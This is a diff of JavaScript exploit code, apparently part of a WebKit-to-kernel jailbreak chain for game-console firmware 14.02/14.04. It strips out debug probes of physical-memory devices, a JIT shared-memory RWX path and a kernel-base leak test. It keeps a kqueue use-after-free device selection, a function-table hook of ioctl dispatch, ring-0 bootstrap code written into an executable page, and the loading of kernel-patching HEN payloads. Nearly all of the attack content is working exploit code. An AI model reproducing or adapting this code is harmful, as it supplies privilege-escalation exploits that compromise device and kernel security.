-              STATE.surfLines.push("[vq16] data: " + _hx.join(' '));
-              // also try querying a stack/heap addr (host().p.addr or 0x1000000)
-              const _vb2 = alloc(_vsz + 8); wipe(_vb2, _vsz + 8);
-              const _vr2 = host().callAddr(_vqsa3, [0x1000000, 0, _vb2.at, _vsz]).i32;
-              STATE.surfLines.push("[vq16] heapQ rv=" + _vr2 + " e=" + host().errno());
-              if (_vr2 === 0) {
-                const _hx2 = [];
-                for (let _bi2 = 0; _bi2 < _vsz; _bi2 += 4) {
-                  _hx2.push(_vb2.dv.getUint32(_bi2, true).toString(16).padStart(8,'0'));
-                }
-                STATE.surfLines.push("[vq16] heap: " + _hx2.join(' '));
-              }
-              break;
-            }
-          }
-          if (!_vq16ok) STATE.surfLines.push("[vq16] all sizes EINVAL");
-        } catch(_e547) { STATE.surfLines.push("[vq16] vmq ex: " + _e547.message); } }
-
-        // D) /dev/mem + /dev/kmem — physical/kernel memory devices
-        { try {
-          const _devlist = ["/dev/mem", "/dev/kmem"];
-          for (const _dn of _devlist) {
-            const _dc = cstr(_dn);
-            const _df = sc(S.open, _dc.at, 0).i32;
-            const _de = host().errno();
-            STATE.surfLines.push("[dev16] open(" + _dn + ") fd=" + _df + " e=" + _de);
-            if (_df >= 0) sc(S.close, _df);
-          }
-        } catch(_ede) { STATE.surfLines.push("[dev16] dev ex: " + _ede.message); } }
-
-      }
-    } catch(e) { say("[direct] ext-scan ex: " + e.message); } }
-
-
-say("[17c] surf-probes-done -- entering apm-preflight");
   // --- APM pre-flight probe ---
   {
     const cloneFd0 = sc(S.open, cstr("/dev/dipsw").at, 0).i32;
@@ -1705,12 +1324,11 @@ say("[17c] surf-probes-done -- entering apm-preflight");
         "/dev/pup_update", "/dev/s3da", "/dev/bluetooth_hid",
         "/dev/devstat",
       ];
-      let _kqNoOpen = 0, _kqNoFilter = 0;
       for (let ci = 0; ci < kqCandidates.length; ci++) {
         const cpath = kqCandidates[ci];
         const cfd = sc(S.open, cstr(cpath).at, 0).i32;
         const cfd2 = cfd < 0 ? sc(S.open, cstr(cpath).at, 2).i32 : cfd;
-        if (cfd2 < 0) { _kqNoOpen++; continue; }
+        if (cfd2 < 0) { say("[kq-probe] " + cpath + " open=NO e=" + host().errno()); continue; }
         const rr = kqTest(cfd2, 0xFFFF);  // EVFILT_READ
         const wr = kqTest(cfd2, 0xFFFE);  // EVFILT_WRITE
         const tag = (rr === 0 ? "RD=OK" : "RD=NO") + " " + (wr === 0 ? "WR=OK" : "WR=NO");
@@ -1724,17 +1342,15 @@ say("[17c] surf-probes-done -- entering apm-preflight");
           say("[kq-probe] " + cpath + " " + tag + " multi=" + (extras.length + 1) + " *** HIT ***");
           for (let mi = 0; mi < extras.length; mi++) sc(S.close, extras[mi]);
           // store first device with kqfilter + multi-open for use in take()
-          if (!_kqDevice && (rr === 0 || wr === 0) && extras.length >= 1) {
+          if (!_kqDevice && rr === 0 && extras.length >= 1) {
             _kqDevice = cpath;
-            say("[kq-probe] >>> selected " + cpath + " as UAF device filt=" + (rr === 0 ? "RD" : "WR") + " (kqfilter + multi-open)");
+            say("[kq-probe] >>> selected " + cpath + " as UAF device (kqfilter + multi-open)");
           }
         } else {
-          say("[kq-probe] " + cpath + " open=YES kqfail RD=" + rr + " WR=" + wr);
-          _kqNoFilter++;
+          say("[kq-probe] " + cpath + " " + tag);
         }
         sc(S.close, cfd2);
       }
-      say("[kq-probe] scan done: " + kqCandidates.length + " candidates, " + _kqNoOpen + " open=NO, " + _kqNoFilter + " open+kqfail");
     }
 
     say("[preflight] dipsw clone=" + (cloneOk ? "ok" : ("REFUSED errno=" + host().errno()))
@@ -1800,181 +1416,11 @@ say("[17c] surf-probes-done -- entering apm-preflight");
       }
     }
   }
-  // --- dmem0 probe DISABLED (ioctls sandbox-blocked, mmap EPERM on all PAs) ---
-  if (false) { try {
-    say("[dmem] probing /dev/dmem0 ioctl+mmap interface ...");
-    const _dmFd = sc(S.open, cstr("/dev/dmem0").at, 2).i32;  // O_RDWR
-    if (_dmFd < 0) {
-      const _dmFd2 = sc(S.open, cstr("/dev/dmem0").at, 0).i32;
-      say("[dmem] O_RDWR refused (e=" + host().errno() + ") O_RDONLY fd=" + _dmFd2);
-      if (_dmFd2 >= 0) sc(S.close, _dmFd2);
-    } else {
-      say("[dmem] fd=" + _dmFd);
-
-      // 1. DIRECT_MEMORY_QUERY 0xc010a406 — struct { paddr:i64, flags:i32, _pad:i32 } (16 bytes)
-      //    Query info about physical address. Try paddr=0, paddr=0x1000, paddr=0x200000.
-      for (let _qpa = 0; _qpa < 3; _qpa++) {
-        const _qpas = [0, 0x1000, 0x200000][_qpa];
-        const _dmqb = alloc(0x20); wipe(_dmqb, 0x20);
-        _dmqb.dv.setUint32(0, _qpas, true); // paddr lo
-        const _dmqrv = sc(S.ioctl, _dmFd, 0xc010a406, _dmqb.at).i32;
-        const _qe = host().errno();
-        say("[dmem] QUERY(0xc010a406) paddr=0x"+_qpas.toString(16)+" rv="+_dmqrv+" e="+_qe);
-        if (_dmqrv === 0) {
-          const _q0l = _dmqb.dv.getUint32(0,true), _q0h = _dmqb.dv.getUint32(4,true);
-          const _q1l = _dmqb.dv.getUint32(8,true), _q1h = _dmqb.dv.getUint32(12,true);
-          say("[dmem] query out: [0]=0x"+_q0h.toString(16)+_q0l.toString(16).padStart(8,"0")
-              +" [8]=0x"+_q1h.toString(16)+_q1l.toString(16).padStart(8,"0"));
-          break;
-        }
-        if (_qe !== 22) break; // stop if not EINVAL (ENOTTY etc means bad cmd)
-      }
-
-      // 2a. Pipe FIONBIO — baseline: does ioctl work at all from WebProcess?
-      //     rv=0 => ioctl syscall is live; dmem0 is specifically blocked
-      //     rv=-1 e=22 => ioctl syscall itself is globally blocked/dead
-      { const _pp = alloc(16); wipe(_pp, 16);
-        const _pprv = sc(S.pipe, _pp.at).i32;  // syscall 42
-        if (_pprv === 0) {
-          const _pfr = _pp.dv.getInt32(0,true);
-          const _fb2 = alloc(4); wipe(_fb2, 4);
-          const _p2rv = sc(S.ioctl, _pfr, 0x8004667e, _fb2.at).i32;
-          say("[dmem] pipe_FIONBIO rv=" + _p2rv + " e=" + host().errno());
-          sc(S.close, _pfr); sc(S.close, _pp.dv.getInt32(4,true));
-        } else { say("[dmem] pipe() failed e=" + host().errno()); }
-      }
-      // 2b. dce FIONBIO — if dce ioctls are reachable when dmem0 is not
-      { const _dcFd = sc(S.open, cstr("/dev/dce").at, 0).i32;
-        if (_dcFd >= 0) {
-          const _fb3 = alloc(4); wipe(_fb3, 4);
-          const _dcrv = sc(S.ioctl, _dcFd, 0x8004667e, _fb3.at).i32;
-          say("[dmem] dce_FIONBIO rv=" + _dcrv + " e=" + host().errno());
-          // also try DIRECT_MEMORY_QUERY on dce just to probe
-          const _fb4 = alloc(0x20); wipe(_fb4, 0x20);
-          const _dqrv = sc(S.ioctl, _dcFd, 0xc010a406, _fb4.at).i32;
-          say("[dmem] dce_QUERY rv=" + _dqrv + " e=" + host().errno());
-          sc(S.close, _dcFd);
-        } else { say("[dmem] dce open failed e=" + host().errno()); }
-      }
-      // 2c. dmem0 mmap physAddr scan — mmap returned EPERM(1) not EINVAL(22),
-      //     suggesting it's NOT sandbox-blocked; try physical offsets > 0
-      //     EPERM = driver rejects that PA (not allocated to us)
-      //     valid VA = mapped physical page
-      { const _scans = [0, 0x1000, 0x200000, 0x1000000, 0x8000000, 0x40000000];
-        for (let _si = 0; _si < _scans.length; _si++) {
-          const _soff = _scans[_si];
-          const _smm = sc(S.mmap, 0, 0x1000, 1, 1, _dmFd, _soff);
-          const _slo = _smm.lo >>> 0, _shi = _smm.hi >>> 0;
-          const _se = host().errno();
-          say("[dmem] mmap_scan pa=0x"+_soff.toString(16)+" lo=0x"+_slo.toString(16)+" e="+_se);
-          if (!(_slo === 0xffffffff && _shi === 0xffffffff)) {
-            say("[dmem] *** mmap_scan HIT pa=0x"+_soff.toString(16)+" va=0x"+_shi.toString(16)+_slo.toString(16).padStart(8,"0"));
-            // read first 32 bytes and log
-            let _rxs = "";
-            for (let _ri = 0; _ri < 32; _ri += 4) {
-              _rxs += _smm.dv ? "?" : sc.read32(v(_slo,_shi), _ri).toString(16).padStart(8,"0") + " ";
-            }
-            say("[dmem] data: " + _rxs);
-            break; // stop at first success
-          }
-        }
-      }
-      // placeholder for original FIONBIO dmem0 test (now known rv=-1 e=22)
-      { const _fb = alloc(4); wipe(_fb, 4);
-        const _fbrv = sc(S.ioctl, _dmFd, 0x8004667e, _fb.at).i32;
-        say("[dmem] dmem_FIONBIO rv=" + _fbrv + " e=" + host().errno()); }
-
-      // 2b. DIRECT_MEMORY_ALLOCATE 0xc028a401 Option A: physAddr output at [0]
-      //     [0 ]: physAddr placeholder (output written by kernel on success)
-      //     [8 ]: searchStart = 0
-      //     [16]: searchEnd   = 0x200000000 (8 GB)
-      //     [24]: len         = 2 MB
-      //     [32]: memType     (0=WB_ONION 1 2 3=WC_GARLIC)
-      let _phLo = 0, _phHi = 0, _dmarv = -1;
-      for (let _mt = 0; _mt <= 3; _mt++) {
-        const _dmab = alloc(0x40); wipe(_dmab, 0x40);
-        // [8] searchStart = 0
-        _dmab.dv.setUint32(8,  0, true); _dmab.dv.setUint32(12, 0, true);
-        // [16] searchEnd = 0x200000000
-        _dmab.dv.setUint32(16, 0, true); _dmab.dv.setUint32(20, 2, true);
-        // [24] len = 2 MB
-        _dmab.dv.setUint32(24, 0x200000, true); _dmab.dv.setUint32(28, 0, true);
-        // [32] memType
-        _dmab.dv.setUint32(32, _mt, true);
-        const _rv = sc(S.ioctl, _dmFd, 0xc028a401, _dmab.at).i32;
-        const _e = host().errno();
-        say("[dmem] ALLOC_A memType=" + _mt + " rv=" + _rv + " e=" + _e);
-        if (_rv === 0) {
-          _dmarv = 0;
-          _phLo = _dmab.dv.getUint32(0, true); _phHi = _dmab.dv.getUint32(4, true);
-          say("[dmem] phys_A=0x"+_phHi.toString(16)+_phLo.toString(16).padStart(8,"0"));
-          break;
-        }
-      }
-      // 2c. Option B: searchStart at [0] overwritten with physAddr on success (+ memType=0)
-      if (_dmarv !== 0) {
-        for (let _mt = 0; _mt <= 3; _mt++) {
-          const _dmab = alloc(0x40); wipe(_dmab, 0x40);
-          // [0] searchStart=0 (physAddr written back here on success)
-          _dmab.dv.setUint32(0,  0, true); _dmab.dv.setUint32(4,  0, true);
-          // [8] searchEnd = 0x200000000
-          _dmab.dv.setUint32(8,  0, true); _dmab.dv.setUint32(12, 2, true);
-          // [16] len = 2 MB
-          _dmab.dv.setUint32(16, 0x200000, true); _dmab.dv.setUint32(20, 0, true);
-          // [24] alignment = 2 MB
-          _dmab.dv.setUint32(24, 0x200000, true); _dmab.dv.setUint32(28, 0, true);
-          // [32] memType
-          _dmab.dv.setUint32(32, _mt, true);
-          const _rv = sc(S.ioctl, _dmFd, 0xc028a401, _dmab.at).i32;
-          const _e = host().errno();
-          say("[dmem] ALLOC_B memType=" + _mt + " rv=" + _rv + " e=" + _e);
-          if (_rv === 0) {
-            _dmarv = 0;
-            _phLo = _dmab.dv.getUint32(0, true); _phHi = _dmab.dv.getUint32(4, true);
-            say("[dmem] phys_B=0x"+_phHi.toString(16)+_phLo.toString(16).padStart(8,"0"));
-            break;
-          }
-        }
-      }
-      if (_dmarv === 0) {
-        // 3. mmap the allocated physical page
-        const _dmmm = sc(S.mmap, 0, 0x200000, 3, 1, _dmFd, v(_phLo, _phHi));
-        const _vaLo = _dmmm.lo >>> 0, _vaHi = _dmmm.hi >>> 0;
-        say("[dmem] mmap(phys) va=0x"+_vaHi.toString(16)+_vaLo.toString(16).padStart(8,"0")+" e="+host().errno());
-        if (!(_vaLo === 0xffffffff && _vaHi === 0xffffffff)) {
-          say("[dmem] *** MMAP OK — " + (0x200000>>>10) + " KB physical page at VA");
-          const _mpv = sc(S.mprotect, v(_vaLo,_vaHi), 0x200000, 7).i32;
-          say("[dmem] mprotect RWX rv=" + _mpv + " e=" + host().errno());
-        }
-        // release
-        const _dmrb = alloc(0x10); wipe(_dmrb, 0x10);
-        _dmrb.dv.setUint32(0,_phLo,true); _dmrb.dv.setUint32(4,_phHi,true);
-        _dmrb.dv.setUint32(8,0x200000,true);
-        sc(S.ioctl, _dmFd, 0xc028a402, _dmrb.at);
-      }
-
-      // 4. mmap at physical offset 0 — expect EPERM(1)/ENOMEM(12) if sandbox blocks,
-      //    or a VA if physical page 0 is accessible (unexpected on retail)
-      const _dm0m = sc(S.mmap, 0, 0x1000, 1, 1, _dmFd, 0);
-      say("[dmem] mmap(offset=0,PROT_READ) lo=0x"+(_dm0m.lo>>>0).toString(16)+" e="+host().errno());
-      if ((_dm0m.lo>>>0) !== 0xffffffff) {
-        let _hx0 = "";
-        const _va0 = v(_dm0m.lo>>>0, _dm0m.hi>>>0);
-        for (let _bi=0; _bi<16; _bi++) _hx0 += ("0"+(host().p.read1(plus(_va0,_bi))&0xff).toString(16)).slice(-2);
-        say("[dmem] phys0_page[0..15]="+_hx0);
-      }
-
-      sc(S.close, _dmFd);
-      say("[dmem] probe done");
-    }
-  } catch(e) { say("[dmem] exception: " + e.message); } }
-
   // --- end APM pre-flight ---
 
   const shot = shooter(gad);
   const hostPage = plus(libc, HOST.page), hostFree = plus(libc, HOST.free);
 
-  say("[17d] apm-done -- kbase scan starting");
   let kbase = STATE.base;
   if (kbase) {
     say("[1] base " + text(kbase) + ", carried over from this boot");
@@ -2220,38 +1666,9 @@ say("[17c] surf-probes-done -- entering apm-preflight");
   let widened = rights;
   if (Math.floor(widened / 0x200) % 2 === 0) widened += 0x200;
 
-  // --- [5-jit] jitshm_create(533) path (run24) ---
-  // Breaks the 14.04 chicken-and-egg: mprotect(hostPage,RWX) needs BOOTSTRAP to have
-  // already patched the kernel, but BOOTSTRAP needs a writable+executable page to live at.
-  // jitshm gives an RWX page from userland without touching the kernel, so we write
-  // BOOTSTRAP there and hook ftab[0x18] to it -- the ioctl dispatch then executes BOOTSTRAP
-  // in ring0 without ever needing hostPage to be writable first.
-  let _jva = null, _jfd_exploit = -1;
-  if (is1404) { try {
-    const _jname2 = cstr("jit0x");
-    if (STATE.stubs && STATE.stubs[533]) {
-      _jfd_exploit = host().callAddr(STATE.stubs[533], [_jname2.at, 0x10000, 0]).i32;
-    }
-    if (_jfd_exploit < 0) _jfd_exploit = sc(533, _jname2.at, 0x10000, 0).i32;
-    if (_jfd_exploit < 0) _jfd_exploit = sc(533, 0, 0x10000, 0).i32;
-    if (_jfd_exploit >= 0) {
-      const _jmm2 = sc(S.mmap, 0, 0x10000, 7, 1, _jfd_exploit, 0);
-      const _jlo2 = _jmm2.lo >>> 0;
-      if (_jlo2 !== 0xffffffff && _jlo2 !== 0) {
-        _jva = v(_jlo2, _jmm2.hi >>> 0);
-        say("[5-jit] RWX page at 0x" + _jlo2.toString(16) + " fd=" + _jfd_exploit + " -- jitshm path ACTIVE");
-      } else {
-        say("[5-jit] mmap failed e=" + host().errno() + " -- using hostFree path");
-        sc(S.close, _jfd_exploit); _jfd_exploit = -1;
-      }
-    } else {
-      say("[5-jit] sc(533) fd=" + _jfd_exploit + " e=" + host().errno() + " -- using hostFree path");
-    }
-  } catch(e) { say("[5-jit] ex: " + e.message); } }
-
   const wRights = alloc(16); wRights.dv.setUint32(0, widened >>> 0, true);
   const wTable = alloc(16); pokeAt(wTable, 0, ftab.at);
-  pokeAt(ftab, 0x18, _jva !== null ? _jva : hostFree);
+  pokeAt(ftab, 0x18, hostFree);
 
   const r3 = shot.take(function (c) {
     c.put(plus(here, 0x5c), wRights.at, 4);
@@ -2260,6 +1677,9 @@ say("[17c] surf-probes-done -- entering apm-preflight");
   say("[5] widen and hook: " + (r3 === null ? ("null -- " + shot.why) : r3));
   if (!ran(r3)) { say("    chain did not run -- kernel untouched"); STATE.retry = true; return false; }
 
+  if (sc(S.mprotect, hostPage, 0x1000, 7).i32 !== 0) {
+    say("    page did not turn writable -- not calling into it"); return false;
+  }
   const boot = unhex(BOOTSTRAP);
   if (K.anchor === 0xe6c30) {
     for (let bi = 0; bi < boot.length - 6; bi++) {
@@ -2271,29 +1691,9 @@ say("[17c] surf-probes-done -- entering apm-preflight");
     }
   }
 
-  // [5c] jitshm path: write BOOTSTRAP to the already-RWX jitshm page.
-  // If that fails (mmap returned a bad VA or write-verify fails), fall back to
-  // hostFree and re-hook the ops table so the ioctl still lands correctly.
-  if (_jva !== null) {
-    wrbuf(_jva, boot);
-    if (!sameBytes(rdbuf(_jva, boot.length), boot)) {
-      say("[5c] jitshm write verify failed -- falling back to hostFree");
-      pokeAt(ftab, 0x18, hostFree);
-      const _r3b = shot.take(function(c) { c.put(plus(file, 0x08), wTable.at, 8); });
-      say("[5c] fallback re-hook: " + (_r3b === null ? ("null -- " + shot.why) : _r3b));
-      _jva = null;
-    } else {
-      say("[5c] BOOTSTRAP written to jitshm RWX page 0x" + (_jva.low >>> 0).toString(16));
-    }
-  }
-  if (_jva === null) {
-    if (sc(S.mprotect, hostPage, 0x1000, 7).i32 !== 0) {
-      say("    page did not turn writable -- not calling into it"); return false;
-    }
-    wrbuf(hostFree, boot);
-    if (!sameBytes(rdbuf(hostFree, boot.length), boot)) {
-      say("    bootstrap did not stick"); return false;
-    }
+  wrbuf(hostFree, boot);
+  if (!sameBytes(rdbuf(hostFree, boot.length), boot)) {
+    say("    bootstrap did not stick"); return false;
   }
 
   const m1 = sc(S.mmap, 0, 0x4000, 3, 0x1002, -1, 0);
@@ -2453,56 +1853,42 @@ say("[17c] surf-probes-done -- entering apm-preflight");
   // RCMgr kernel-code mutations. This feature is not required to initialize HEN.
 
   /* ---- EXERCISE ps4-hen RAW PAYLOAD, NO BINARY REWRITES ----
-     run22: at sprays=48 (~66MB total), post-escape fetch is safe.
-     14.04: loadPayload("hen1404.bin") -- fetches inline, no pre-fetch needed.
-     14.02: loadPayload("hen1402_184.bin", preflightHen) -- vorab, no second fetch. */
-  if (!is1404) {
-    const payloadFile = "hen1402_184.bin";
-    say("[p] Attempting ps4-hen raw payload (" + payloadFile + ") for fw 14.02");
-    try {
-      iface.payload = await loadPayload(payloadFile, preflightHen);
-    } catch (e) {
-      say("[p] Error starting HEN thread: " + (e && e.message));
-      iface.payload = false;
-    }
-    if (!iface.payload) {
-      say("[p] HEN thread failed to start; no success reported");
-      return false;
-    }
-    say("[p] HEN thread created; waiting 4s then reading hook sites for verification");
-    say("  Kernel patch readback: " + done + "/" + PATCHES.length + " (not semantic validation)");
-    say("  THIS IS AN EXPERIMENTAL 14.02 TEST, NOT CONFIRMED SUCCESS");
-    (function() {
-      var _k = k, _kbase = kbase, _is1404 = is1404;
-      setTimeout(function() {
-        try {
-          verifyHenHooks(_k, _kbase, _is1404);
-        } catch (e) {
-          say("[hen-beacon] verification threw: " + (e && e.message));
-        }
-      }, 4000);
-    })();
-  } else {
-    say("[p] 14.04: loading hen1404.bin (sprays=48, ~66MB -- post-escape fetch safe)");
-    try {
-      iface.payload = await loadPayload("hen1404.bin");
-    } catch (e) {
-      say("[p] 14.04 HEN error: " + (e && e.message));
-      iface.payload = false;
-    }
-    if (!iface.payload) {
-      say("[p] 14.04 HEN thread did NOT start");
-    } else {
-      say("[p] 14.04 HEN thread started -- GoldHEN should be active");
-      (function() {
-        var _k = k, _kbase = kbase, _is1404 = is1404;
-        setTimeout(function() {
-          try { verifyHenHooks(_k, _kbase, _is1404); }
-          catch (e) { say("[hen-beacon] threw: " + (e && e.message)); }
-        }, 4000);
-      })();
-    }
+     14.04 path: hen1404.bin ONLY. No fallback -- hen1402_184.bin hardcodes
+       14.02 kernel RVAs and would write hooks into unrelated 14.04 code.
+     14.02 path: hen1402_184.bin (Scene-Collective pre-release-main-184).
+     A pthread_create(0) result is NOT HEN initialized.
+     Upstream afterglow's raw-ps4-hen path also runs a userland thread.
+     Kernel patches are UNVERIFIED for 14.04; verified for 14.02 clean-kernel. */
+  const payloadFile = is1404 ? "hen1404.bin" : "hen1402_184.bin";
+  say("[p] Attempting ps4-hen raw payload (" + payloadFile + ") for fw " + (is1404 ? "14.04" : "14.02"));
+  try {
+    iface.payload = await loadPayload(payloadFile);
+  } catch (e) {
+    say("[p] Error starting HEN thread: " + (e && e.message));
+    iface.payload = false;
   }
+  if (!iface.payload) {
+    say("[p] HEN thread failed to start; no success reported");
+    return false;
+  }
+  say("[p] HEN thread created; waiting 4s then reading hook sites for verification");
+  say("  Kernel patch readback: " + done + "/" + PATCHES.length + " (not semantic validation)");
+  say("  THIS IS AN EXPERIMENTAL " + (is1404 ? "14.04" : "14.02") + " TEST, NOT CONFIRMED SUCCESS");
+
+  // Fire-and-forget: verify HEN hook sites 4 seconds after thread creation.
+  // Does not block the return. The beacon log lines appear after the delay.
+  // Keep k and kbase alive in closure — they remain valid after teardown
+  // because the kernel stub in HOST memory persists until reboot.
+  (function() {
+    var _k = k, _kbase = kbase, _is1404 = is1404;
+    setTimeout(function() {
+      try {
+        verifyHenHooks(_k, _kbase, _is1404);
+      } catch (e) {
+        say("[hen-beacon] verification threw: " + (e && e.message));
+      }
+    }, 4000);
+  })();
 
   return iface;
 }
@@ -2604,88 +1990,6 @@ async function loadPayload(url, vorab) {
   return started;
 }
 
-/* rwxtest — anonymous RWX mmap executability + sidt/sgdt kbase probe.
- * Runs AFTER the WebKit primitive is established. Steps:
- *   1. mmap(NULL,0x1000,7,0x1002,-1,0) — direct PROT_RWX anonymous page
- *   2. Write bare-ret (C3) → call → log "bare ret SURVIVED" (page is executable)
- *   3. Write sidt [rdi]; ret (0F 01 0F C3) → call → log idtr, derive kbase
- *   4. Write sgdt [rdi]; ret (0F 01 07 C3) → call → log gdt base, derive kbase
- * Log lines are synced to log-server via say() before each call.
- * When the process dies at a step, the last logged line marks the failure point. */
-export function rwxtest(ctx) {
-  STATE.ctx = ctx;
-  const say = function(msg) { ctx.mark("rwx", msg); };
-
-  const noStub = seedStubs();
-  if (noStub.length) {
-    say("missing stubs: " + noStub.join(",") + " -- cannot call mmap");
-    return;
-  }
-
-  // mmap(NULL, 0x1000, PROT_READ|PROT_WRITE|PROT_EXEC=7, MAP_PRIVATE|MAP_ANON=0x1002, -1, 0)
-  const mr = sc(S.mmap, 0, 0x1000, 7, 0x1002, -1, 0);
-  const pg = v(mr.lo >>> 0, mr.hi >>> 0);
-  say("mmap RWX rc=" + (mr.lo >>> 0) + " e=" + host().errno()
-      + " addr=0x" + (mr.hi >>> 0).toString(16) + (mr.lo >>> 0).toString(16).padStart(8, "0"));
-  if (mr.i32 === -1 || (mr.hi >>> 0) === 0) {
-    say("mmap FAILED -- no exec page");
-    return;
-  }
-
-  // Test 1: bare ret (C3) — proves the page is actually executable
-  codeAt(pg, 0).hex("c3");
-  say("calling bare ret");
-  try {
-    const r1 = ctx.callAddr(pg, []);
-    say("bare ret SURVIVED -- page is executable (rax.lo=" + (r1 && r1.lo) + ")");
-  } catch (e) {
-    say("bare ret THREW: " + (e && e.message || String(e)));
-    return;
-  }
-
-  // Test 2: sidt [rdi]; ret (0F 01 0F C3) — leaks IDTR.base → kbase = base - 0x21c1a00
-  const idtBuf = alloc(16);
-  idtBuf.u8.fill(0);
-  codeAt(pg, 0).hex("0f010fc3");
-  say("calling sidt");
-  try {
-    ctx.callAddr(pg, [idtBuf.at]);
-    const idtBaseLo = idtBuf.dv.getUint32(2, true) >>> 0;
-    const idtBaseHi = idtBuf.dv.getUint32(6, true) >>> 0;
-    const idtLimit  = idtBuf.dv.getUint16(0, true);
-    say("sidt SURVIVED idtr=0x" + idtBaseHi.toString(16) + idtBaseLo.toString(16).padStart(8, "0")
-        + " limit=0x" + idtLimit.toString(16));
-    const borrow = (idtBaseLo >>> 0) < 0x21c1a00 ? 1 : 0;
-    const kbLo   = (idtBaseLo - 0x21c1a00) >>> 0;
-    const kbHi   = (idtBaseHi - borrow) >>> 0;
-    say("kbase=0x" + kbHi.toString(16) + kbLo.toString(16).padStart(8, "0") + "  (sidt: idtr-0x21c1a00)");
-  } catch (e) {
-    say("sidt THREW: " + (e && e.message || String(e)) + " -- falling to sgdt");
-  }
-
-  // Test 3: sgdt [rdi]; ret (0F 01 07 C3) — leaks GDTR.base → kbase = base - 0x21c0000
-  const gdtBuf = alloc(16);
-  gdtBuf.u8.fill(0);
-  codeAt(pg, 0).hex("0f0107c3");
-  say("calling sgdt");
-  try {
-    ctx.callAddr(pg, [gdtBuf.at]);
-    const gdtBaseLo = gdtBuf.dv.getUint32(2, true) >>> 0;
-    const gdtBaseHi = gdtBuf.dv.getUint32(6, true) >>> 0;
-    const gdtLimit  = gdtBuf.dv.getUint16(0, true);
-    say("sgdt SURVIVED gdt=0x" + gdtBaseHi.toString(16) + gdtBaseLo.toString(16).padStart(8, "0")
-        + " limit=0x" + gdtLimit.toString(16));
-    const borrow2 = (gdtBaseLo >>> 0) < 0x21c0000 ? 1 : 0;
-    const kb2Lo   = (gdtBaseLo - 0x21c0000) >>> 0;
-    const kb2Hi   = (gdtBaseHi - borrow2) >>> 0;
-    say("kbase=0x" + kb2Hi.toString(16) + kb2Lo.toString(16).padStart(8, "0") + "  (sgdt: gdt-0x21c0000)");
-  } catch (e) {
-    say("sgdt THREW: " + (e && e.message || String(e)));
-  }
-
-  say("rwxtest done");
-}
-
 /* End of file */
 export async function runAfterglow(ctx, opts) {
   const max = (opts && opts.tries) || 4;
@@ -2693,15 +1997,7 @@ export async function runAfterglow(ctx, opts) {
     const r = await attempt(ctx, opts);
     if (r) return r;
     if (!STATE.retry) return false;
-    if (n === max) {
-      say("gave up after " + n + " attempts");
-      if (STATE.surfLines && STATE.surfLines.length) {
-        say("[surf-recap]");
-        for (var _si = 0; _si < STATE.surfLines.length; _si++) say(STATE.surfLines[_si]);
-        try { document.title = "SURF: " + STATE.surfLines.join(" | "); } catch(e) {}
-      }
-      return false;
-    }
+    if (n === max) { say("gave up after " + n + " attempts"); return false; }
     say("attempt " + n + " fell short -- going again");
     await new Promise(function (ok) { setTimeout(ok, 400); });
   }
